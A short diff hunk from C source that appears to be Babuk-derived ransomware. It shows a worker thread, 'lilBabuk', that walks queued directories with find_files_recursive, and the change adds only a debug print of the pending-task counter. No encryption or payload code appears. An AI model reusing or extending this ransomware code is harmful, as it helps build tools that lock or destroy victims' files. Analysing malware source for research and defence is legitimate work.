@@ -660,7 +660,7 @@ DWORD WINAPI lilBabuk(LPVOID lpData) {
             if ((path = _que_pop(&que_p, FALSE, &iError)) != 0) {
                 find_files_recursive(path);
                 _hfree(path);
-                InterlockedDecrement(&g_pend);
+                InterlockedDecrement(&g_pend); { char pb[24]; wsprintfA(pb, "PEND=%ld", g_pend); _mk(pb); }
             }
             else { int spin = 0; while (InterlockedCompareExchange(&g_pend, 0, 0) != 0) { if (_que_pop(&que_p, FALSE, &iError) != 0) { spin = 0; break; } if (++spin > 400) break; Sleep(1); } if (spin > 400) break; }
 
